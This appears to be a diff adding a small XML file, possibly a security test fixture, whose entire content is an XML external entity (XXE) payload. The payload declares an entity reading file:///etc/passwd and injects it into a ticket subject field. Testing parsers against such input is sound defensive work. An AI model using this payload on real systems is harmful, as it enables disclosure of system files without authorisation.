@@ -1,0 +1,1 @@
+<?xml version="1.0"?><!DOCTYPE t [<!ENTITY x SYSTEM "file:///etc/passwd">]><tickets><ticket><subject>&x;</subject></ticket></tickets>
